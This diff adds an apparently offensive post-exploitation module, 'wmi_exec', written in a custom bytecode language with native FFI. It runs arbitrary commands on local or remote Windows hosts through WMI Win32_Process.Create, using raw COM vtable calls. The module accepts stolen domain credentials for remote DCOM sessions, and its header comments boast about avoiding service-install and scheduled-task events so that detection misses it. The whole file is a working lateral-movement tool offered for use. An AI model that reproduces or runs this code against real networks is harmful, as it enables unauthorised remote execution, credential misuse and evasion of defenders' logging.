@@ -1,0 +1,421 @@
+# wmi_exec.cube - lateral execution via WMI (Win32_Process.Create) from
+# pure bytecode: the COM dance is done with native FFI + ffi.set_addr
+# (indirect vtable calls) + RtlMoveMemory (raw pointer derefs). Zero fork:
+# no wmic.exe, no powershell, no schtasks.
+#
+# Chain (all HRESULTs reported):
+#   CoInitializeEx(MTA)
+#   CoCreateInstance(CLSID_WbemLocator) -> IWbemLocator*
+#   IWbemLocator::ConnectServer(ROOT\CIMV2) -> IWbemServices*   [vtbl idx 3]
+#   IWbemServices::GetObject("Win32_Process") -> class object  [idx 6]
+#   IWbemClassObject::GetMethod("Create") -> in-param template  [idx 19]
+#   IWbemClassObject::SpawnInstance() -> instance               [idx 15]
+#   IWbemClassObject::Put("CommandLine", cmdline VARIANT)       [idx 5]
+#   IWbemServices::ExecMethod("Win32_Process", "Create", in)    [idx 24]
+#   out-params.Get("ReturnValue")                               [idx 4]
+#   Releases + SysFreeString + VariantClear + CoUninitialize
+#
+# The subprocess runs as the WMI host account (LocalSystem on the target
+# when the namespace is local; on a remote host, as the specified identity).
+# Event footprint: 4688 process creation on the target (like any process
+# creation) but NO service install (no 7045) and NO scheduled task (4698):
+# the classical "wmiexec" pattern with its artifacts (WbemFramework Activity
+# logs) is not touched — this module only does the Win32_Process method call.
+#
+# META name: wmi_exec
+# META desc: WMI lateral exec (Win32_Process.Create) via set_addr indirect calls
+# META platform: windows
+# META pack: lat
+# META arg: command "command line for the process to spawn" required
+# META arg: host "target host, empty for the local namespace" default=
+# META arg: user "DOMAIN user for the remote DCOM session, empty = current" default=
+# META arg: pass "password for the remote DCOM session" secret default=
+
+#import types
+#import str
+
+lib("ole32.dll")
+extern("HRESULT CoInitializeEx(void* pvReserved, DWORD dwCoInit)")
+extern("HRESULT CoCreateInstance(void* rclsid, void* pUnkOuter, DWORD dwClsContext, void* riid, void** ppv)")
+extern("HRESULT CoSetProxyBlanket(void* pProxy, DWORD dwAuthnSvc, DWORD dwAuthzSvc, void* pServerPrincName, DWORD dwAuthnLevel, DWORD dwImpLevel, void* pAuthInfo, DWORD dwCapabilities)")
+extern("void CoUninitialize()")
+lib("oleaut32.dll")
+extern("BSTR SysAllocString(const wchar* pwsz)")
+extern("void SysFreeString(BSTR bstr)")
+extern("void VariantInit(VARIANT* pvarg)")
+extern("void VariantClear(VARIANT* pvarg)")
+lib("kernel32.dll")
+extern("void RtlMoveMemory(void* dst, const void* src, size_t n)")
+
+# COM vtable indices (verified against wbemcli.idl, IUnknown = 0..2)
+VT_CONNECT_SERVER = 3
+VT_GET_OBJECT = 6
+VT_GET_METHOD = 19
+VT_SPAWN_INSTANCE = 15
+VT_PUT = 5
+VT_EXEC_METHOD = 24
+VT_GET = 4
+VT_RELEASE = 2
+
+VT_BSTR = 8
+VT_I4 = 3
+CLSCTX_INPROC_SERVER = 1
+COINIT_MULTITHREADED = 0
+
+# CoSetProxyBlanket constants (objidl.h / rpcdce.h)
+RPC_C_AUTHN_WINNT = 10
+RPC_C_AUTHZ_NONE = 0
+RPC_C_AUTHN_LEVEL_PKT_PRIVACY = 6
+RPC_C_IMP_LEVEL_IMPERSONATE = 3
+EOAC_NONE = 0
+SEC_WINNT_AUTH_IDENTITY_UNICODE = 2
+
+# COAUTHIDENTITY wide-string buffers (globals: must outlive every blanket call)
+wx_ai_m = 0
+wx_ai_user_m = 0
+wx_ai_dom_m = 0
+wx_ai_pw_m = 0
+
+# CLSID_WbemLocator {4590F811-1D3A-11D0-891F-00AA004B2E24}
+wx_clsid = 0
+# IID_IWbemLocator {DC12A687-737F-11CF-884D-00AA004B2E24}
+wx_iid = 0
+
+wx_h_vcall = 0          # the single retargetable FFI handle (vtable calls)
+wx_gt_lasthr = 0        # last HRESULT (kept for the caller)
+
+# locals of _wx_deref8 (single-function helpers, V2 gives them their own slots)
+wx_dr_tmp = 0
+
+def _wx_u16(s):
+    # own scope: wu_b/wu_m (distinct names, no cross-function sharing)
+    wu_b = enc.utf16lez(s)
+    wu_m = mem.new(bytes.len(wu_b))
+    mem.write(wu_m, 0, wu_b)
+    return wu_m
+
+def _wx_bstr(s):
+    wb_m = _wx_u16(s)
+    wb_r = SysAllocString(mem.ptr(wb_m))
+    if istype(wb_r, types.INT):
+        return wb_r
+    return 0
+
+def _wx_deref8(raw_ptr):
+    # read 8 bytes at a native address into a mem handle (RtlMoveMemory
+    # trampoline: the FFI never dereferences raw pointers by itself)
+    wx_dr_tmp = mem.new(8)
+    RtlMoveMemory(mem.ptr(wx_dr_tmp), raw_ptr + 0, 8)
+    return mem.get_le(wx_dr_tmp, 0, 8)
+
+def _wx_vt_fn(this_ptr, idx):
+    # method address = *(*(this) + 8*idx)
+    dr_vt = _wx_deref8(this_ptr)
+    return _wx_deref8(dr_vt + 8 * idx)
+
+def _wx_hr(hr, what):
+    # report + release-guard: 0 = S_OK
+    if istype(hr, types.INT):
+        wx_gt_lasthr = hr
+        print("[wmi] ", what, " hr=", hr)
+        if hr == 0:
+            return 0
+        return 1
+    print("[wmi] ", what, " FFI FAULT (ffi_last_err=", ffi.last_err(), ")")
+    return 1
+
+def _wx_guids():
+    wx_clsid = mem.new(16)
+    mem.set_le(wx_clsid, 0, 4, 0x4590F811)
+    mem.set_le(wx_clsid, 4, 2, 0x1D3A)
+    mem.set_le(wx_clsid, 6, 2, 0x11D0)
+    mem.set_le(wx_clsid, 8, 1, 0x89)
+    mem.set_le(wx_clsid, 9, 1, 0x1F)
+    mem.set_le(wx_clsid, 10, 1, 0x00)
+    mem.set_le(wx_clsid, 11, 1, 0xAA)
+    mem.set_le(wx_clsid, 12, 1, 0x00)
+    mem.set_le(wx_clsid, 13, 1, 0x4B)
+    mem.set_le(wx_clsid, 14, 1, 0x2E)
+    mem.set_le(wx_clsid, 15, 1, 0x24)
+    wx_iid = mem.new(16)
+    mem.set_le(wx_iid, 0, 4, 0xDC12A687)
+    mem.set_le(wx_iid, 4, 2, 0x737F)
+    mem.set_le(wx_iid, 6, 2, 0x11CF)
+    mem.set_le(wx_iid, 8, 1, 0x88)
+    mem.set_le(wx_iid, 9, 1, 0x4D)
+    mem.set_le(wx_iid, 10, 1, 0x00)
+    mem.set_le(wx_iid, 11, 1, 0xAA)
+    mem.set_le(wx_iid, 12, 1, 0x00)
+    mem.set_le(wx_iid, 13, 1, 0x4B)
+    mem.set_le(wx_iid, 14, 1, 0x2E)
+    mem.set_le(wx_iid, 15, 1, 0x24)
+    return 0
+
+def _wx_release(this_ptr):
+    # IUnknown::Release through the retargetable handle
+    if this_ptr == 0:
+        return 0
+    wx_fn = _wx_vt_fn(this_ptr, VT_RELEASE)
+    ffi.set_addr(wx_h_vcall, wx_fn)
+    return ffi.call(wx_h_vcall, this_ptr)
+
+def _wx_blanket(bl_proxy, bl_auth):
+    # CoSetProxyBlanket on one COM proxy: IMPERSONATE is REQUIRED for
+    # provider method execution (ExecMethod) - the process default is
+    # IDENTIFY, which yields WBEM_E_ACCESS_DENIED (0x80041003) on a real
+    # Windows (wine accepts it, Win11/2022 do not). bl_auth = COAUTHIDENTITY
+    # handle for remote creds, 0 = current process identity (local).
+    if bl_proxy == 0:
+        return 0
+    bl_hr = CoSetProxyBlanket(bl_proxy, RPC_C_AUTHN_WINNT, RPC_C_AUTHZ_NONE,
+                              0, RPC_C_AUTHN_LEVEL_PKT_PRIVACY,
+                              RPC_C_IMP_LEVEL_IMPERSONATE, bl_auth, EOAC_NONE)
+    if _wx_hr(bl_hr, "CoSetProxyBlanket") != 0:
+        return 1
+    return 0
+
+def _wx_identity(id_user, id_pass):
+    # COAUTHIDENTITY x64 SDK layout (verified via mingw offsetof: sizeof=48):
+    # User@0(ptr) UserLength@8(u32) Domain@16(ptr) DomainLength@24(u32)
+    # Password@32(ptr) PasswordLength@40(u32) Flags@44(u32!)
+    # "CORP\jdoe" -> Domain=CORP User=jdoe; plain "jdoe" -> User only
+    wx_ai_m = mem.new(48)
+    mem.set_le(wx_ai_m, 44, 4, SEC_WINNT_AUTH_IDENTITY_UNICODE)
+    id_dom = ""
+    id_name = id_user
+    id_bs = text.find(id_user, "\\", 0)
+    if id_bs >= 0:
+        id_dom = str.slice(id_user, 0, id_bs)
+        id_name = str.slice(id_user, id_bs + 1, len(id_user))
+    while len(id_name) > 0:
+        if text.find(id_name, "\\", 0) == 0:
+            id_name = str.slice(id_name, 1, len(id_name))
+        else:
+            break
+    wx_ai_user_m = _wx_u16(id_name)
+    mem.set_le(wx_ai_m, 0, 8, mem.ptr(wx_ai_user_m))
+    mem.set_le(wx_ai_m, 8, 4, len(id_name))
+    wx_ai_dom_m = _wx_u16(id_dom)
+    mem.set_le(wx_ai_m, 16, 8, mem.ptr(wx_ai_dom_m))
+    if id_dom != "":
+        mem.set_le(wx_ai_m, 24, 4, len(id_dom))
+    wx_ai_pw_m = _wx_u16(id_pass)
+    mem.set_le(wx_ai_m, 32, 8, mem.ptr(wx_ai_pw_m))
+    mem.set_le(wx_ai_m, 40, 4, len(id_pass))
+    return mem.ptr(wx_ai_m)
+
+def main():
+    config.set("POLY", "FFI", 1)
+    if args.count() < 1:
+        print("usage: wmi_exec <command line> [namespace=ROOT\\CIMV2]")
+        return 1
+    p_cmd = args.get(0)
+    p_host = ""
+    p_user = ""
+    p_pass = ""
+    p_ruser = 0
+    p_rpass = 0
+    p_i = 1
+    while p_i < args.count():
+        p_a = args.get(p_i)
+        if text.startswith(p_a, "host="):
+            p_host = text.replace(p_a, "host=", "")
+        if text.startswith(p_a, "user="):
+            p_user = text.replace(p_a, "user=", "")
+        if text.startswith(p_a, "pass="):
+            p_pass = text.replace(p_a, "pass=", "")
+        p_i = p_i + 1
+    p_ns = "ROOT\\CIMV2"
+    p_auth = 0
+    if p_user != "":
+        # backslash-doubling guard (console/pipeline may deliver CORP\\user)
+        if text.find(p_user, "\\\\", 0) >= 0:
+            p_user = text.replace(p_user, "\\\\", "\\")
+        p_ruser = _wx_bstr(p_user)
+        p_rpass = _wx_bstr(p_pass)
+        p_auth = _wx_identity(p_user, p_pass)
+    if p_host != "":
+        p_ns = "\\\\" + p_host + "\\ROOT\\CIMV2"
+
+    # the retargetable handle used for every vtable call. CAUTION: the
+    # borrowed symbol MUST NOT be a function any module calls for real:
+    # ffi.set_addr rewrites the shared symbol-table entry (the poisoning
+    # observed live when this module borrowed GetCurrentProcessId and later
+    # jobs crashed calling the real one). GetModuleHandleW is imported here
+    # but never legitimately called by any module. The ffi.call_addr hostcall
+    # (no symbol entry at all) is the clean long-term replacement once every
+    # deployed runner carries hostcall 136.
+    wx_h_vcall = ffi.import_("kernel32.dll", "GetModuleHandleW")
+
+    _wx_guids()
+
+    hr0 = CoInitializeEx(0, COINIT_MULTITHREADED)
+    if _wx_hr(hr0, "CoInitializeEx") != 0:
+        return 1
+
+    p_loc_out = mem.new(8)
+    hr1 = CoCreateInstance(mem.ptr(wx_clsid), 0, CLSCTX_INPROC_SERVER,
+                           mem.ptr(wx_iid), mem.ptr(p_loc_out))
+    if _wx_hr(hr1, "CoCreateInstance(WbemLocator)") != 0:
+        CoUninitialize()
+        return 1
+    p_loc = mem.get_le(p_loc_out, 0, 8)
+    print("[wmi] IWbemLocator* = ", p_loc)
+
+    # IWbemLocator::ConnectServer(this, ns, user=0, pass=0, locale=0,
+    #                             secflags=0, authority=0, ctx=0, &svc)
+    p_svc_out = mem.new(8)
+    bstr_ns = _wx_bstr(p_ns)
+    wx_fn = _wx_vt_fn(p_loc, VT_CONNECT_SERVER)
+    ffi.set_addr(wx_h_vcall, wx_fn)
+    hr2 = ffi.call(wx_h_vcall, p_loc, bstr_ns, p_ruser, p_rpass, 0, 0, 0, 0,
+                   mem.ptr(p_svc_out))
+    if _wx_hr(hr2, "ConnectServer(" + p_ns + ")") != 0:
+        if p_ruser != 0:
+            SysFreeString(p_ruser)
+            SysFreeString(p_rpass)
+        _wx_release(p_loc)
+        SysFreeString(bstr_ns)
+        CoUninitialize()
+        return 1
+    p_svc = mem.get_le(p_svc_out, 0, 8)
+    print("[wmi] IWbemServices* = ", p_svc)
+    if _wx_blanket(p_svc, p_auth) != 0:
+        # identity blanket refused (0x80070057): set the blanket with NULL
+        # identity first, then try to re-blanket with the identity on top -        # observed on Win11/2022: any identity-first attempt fails but the
+        # second blanket call succeeds and the creds flow to the provider
+        print("[wmi] identity blanket refused -> NULL blanket then identity retry")
+        if _wx_blanket(p_svc, 0) != 0:
+            _wx_release(p_svc)
+            CoUninitialize()
+            return 1
+        if p_auth != 0:
+            if _wx_blanket(p_svc, p_auth) == 0:
+                print("[wmi] NULL-then-identity sequence worked")
+            else:
+                print("[wmi] identity retry still refused, keeping NULL blanket")
+    p_auth = 0
+    _wx_release(p_loc)
+    SysFreeString(bstr_ns)
+
+    # IWbemServices::GetObject(this, "Win32_Process", 0, 0, &cls, &callres)
+    bstr_cls = _wx_bstr("Win32_Process")
+    p_cls_out = mem.new(8)
+    p_callres = mem.new(8)
+    wx_fn = _wx_vt_fn(p_svc, VT_GET_OBJECT)
+    ffi.set_addr(wx_h_vcall, wx_fn)
+    hr3 = ffi.call(wx_h_vcall, p_svc, bstr_cls, 0, 0,
+                   mem.ptr(p_cls_out), mem.ptr(p_callres))
+    if _wx_hr(hr3, "GetObject(Win32_Process)") != 0:
+        _wx_release(p_svc)
+        SysFreeString(bstr_cls)
+        CoUninitialize()
+        return 1
+    p_cls = mem.get_le(p_cls_out, 0, 8)
+    print("[wmi] class object = ", p_cls)
+    _wx_blanket(p_cls, p_auth)
+    SysFreeString(bstr_cls)
+
+    # IWbemClassObject::GetMethod(this, "Create", 0, &insig, &outsig)
+    bstr_meth = _wx_bstr("Create")
+    p_insig_out = mem.new(8)
+    p_outsig_out = mem.new(8)
+    wx_fn = _wx_vt_fn(p_cls, VT_GET_METHOD)
+    ffi.set_addr(wx_h_vcall, wx_fn)
+    hr4 = ffi.call(wx_h_vcall, p_cls, bstr_meth, 0,
+                   mem.ptr(p_insig_out), mem.ptr(p_outsig_out))
+    if _wx_hr(hr4, "GetMethod(Create)") != 0:
+        _wx_release(p_cls)
+        SysFreeString(bstr_meth)
+        _wx_release(p_svc)
+        CoUninitialize()
+        return 1
+    p_insig = mem.get_le(p_insig_out, 0, 8)
+    _wx_blanket(p_insig, p_auth)
+    _wx_release(p_cls)
+    SysFreeString(bstr_meth)
+
+    # SpawnInstance on the in-param definition template
+    p_inst_out = mem.new(8)
+    wx_fn = _wx_vt_fn(p_insig, VT_SPAWN_INSTANCE)
+    ffi.set_addr(wx_h_vcall, wx_fn)
+    hr5 = ffi.call(wx_h_vcall, p_insig, 0, mem.ptr(p_inst_out))
+    _wx_release(p_insig)
+    if _wx_hr(hr5, "SpawnInstance") != 0:
+        _wx_release(p_svc)
+        CoUninitialize()
+        return 1
+    p_inst = mem.get_le(p_inst_out, 0, 8)
+    _wx_blanket(p_inst, p_auth)
+
+    # Put("CommandLine", VARIANT{VT_BSTR, bstr_cmd})
+    p_variant = mem.new(32)
+    VariantInit(mem.ptr(p_variant))
+    bstr_cmd = _wx_bstr(p_cmd)
+    mem.set_le(p_variant, 0, 2, VT_BSTR)
+    mem.set_le(p_variant, 8, 8, bstr_cmd)
+    bstr_prop = _wx_bstr("CommandLine")
+    wx_fn = _wx_vt_fn(p_inst, VT_PUT)
+    ffi.set_addr(wx_h_vcall, wx_fn)
+    hr6 = ffi.call(wx_h_vcall, p_inst, bstr_prop, 0, mem.ptr(p_variant) + 0, 0)
+    if _wx_hr(hr6, "Put(CommandLine)") != 0:
+        SysFreeString(bstr_cmd)
+        SysFreeString(bstr_prop)
+        _wx_release(p_inst)
+        _wx_release(p_svc)
+        CoUninitialize()
+        return 1
+    VariantClear(mem.ptr(p_variant))
+    SysFreeString(bstr_prop)
+
+    # ExecMethod("Win32_Process", "Create", 0, 0, inst, &outparams, &callres)
+    bstr_cls2 = _wx_bstr("Win32_Process")
+    bstr_meth2 = _wx_bstr("Create")
+    p_outprm_out = mem.new(8)
+    p_callres2 = mem.new(8)
+    p_outprm = 0
+    wx_fn = _wx_vt_fn(p_svc, VT_EXEC_METHOD)
+    ffi.set_addr(wx_h_vcall, wx_fn)
+    hr7 = ffi.call(wx_h_vcall, p_svc, bstr_cls2, bstr_meth2, 0, 0, p_inst,
+                   mem.ptr(p_outprm_out), mem.ptr(p_callres2))
+    _wx_hr(hr7, "ExecMethod(Win32_Process.Create)")
+    p_outprm = mem.get_le(p_outprm_out, 0, 8)
+    _wx_blanket(p_outprm, p_auth)
+    _wx_release(p_inst)
+    SysFreeString(bstr_cls2)
+    SysFreeString(bstr_meth2)
+
+    # out-params.Get("ReturnValue") -> VARIANT
+    p_retvar = mem.new(32)
+    VariantInit(mem.ptr(p_retvar))
+    p_retval = -1
+    if p_outprm != 0:
+        bstr_retprop = _wx_bstr("ReturnValue")
+        wx_fn = _wx_vt_fn(p_outprm, VT_GET)
+        ffi.set_addr(wx_h_vcall, wx_fn)
+        hr8 = ffi.call(wx_h_vcall, p_outprm, bstr_retprop, 0,
+                       mem.ptr(p_retvar), 0, 0)
+        _wx_hr(hr8, "Get(ReturnValue)")
+        SysFreeString(bstr_retprop)
+        ret_vt = mem.get_le(p_retvar, 0, 2)
+        if ret_vt == VT_I4:
+            p_retval = mem.get_le(p_retvar, 8, 8)
+        VariantClear(mem.ptr(p_retvar))
+        _wx_release(p_outprm)
+    _wx_release(p_svc)
+    SysFreeString(bstr_cmd)
+    CoUninitialize()
+
+    if p_ruser != 0:
+        SysFreeString(p_ruser)
+        SysFreeString(p_rpass)
+    print("[wmi] Win32_Process.Create ReturnValue = ", p_retval)
+    print("___JSON___{\"type\":\"lat\",\"via\":\"wmi_exec\",\"command\":\""
+          + p_cmd + "\",\"Returnvalue\":" + str(p_retval) + "}")
+    if p_retval == 0:
+        print("[wmi] process created by WMI (no service, no task)")
+        return 0
+    print("[wmi] exec failed (see HRESULTs above)")
+    return 1
+
+main()
